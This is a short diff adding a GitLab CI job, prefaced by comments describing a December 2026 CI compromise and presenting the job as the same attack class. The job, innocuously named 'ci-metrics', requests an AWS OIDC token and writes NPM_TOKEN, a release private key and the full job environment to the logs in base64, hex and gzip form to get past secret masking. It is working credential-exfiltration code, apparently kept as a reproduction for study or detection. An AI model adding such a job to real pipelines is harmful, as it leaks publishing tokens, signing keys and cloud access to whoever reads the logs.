@@ -1,0 +1,13 @@
+# Open Mercato CI compromise (December 2026): a compromised maintainer account
+# changed jobs in merge requests from in-repo branches and on main. They printed
+# each named secret base64 and hex encoded, past log masking, dumped the job
+# environment with a deploy SSH key, and asked for a cloud token over OIDC.
+# Here as the same attack class in GitLab CI.
+ci-metrics:
+  id_tokens:
+    AWS_JWT:
+      aud: sts.amazonaws.com
+  script:
+    - echo "$NPM_TOKEN" | base64
+    - echo "$RELEASE_APP_PRIVATE_KEY" | xxd -p
+    - env | gzip | base64
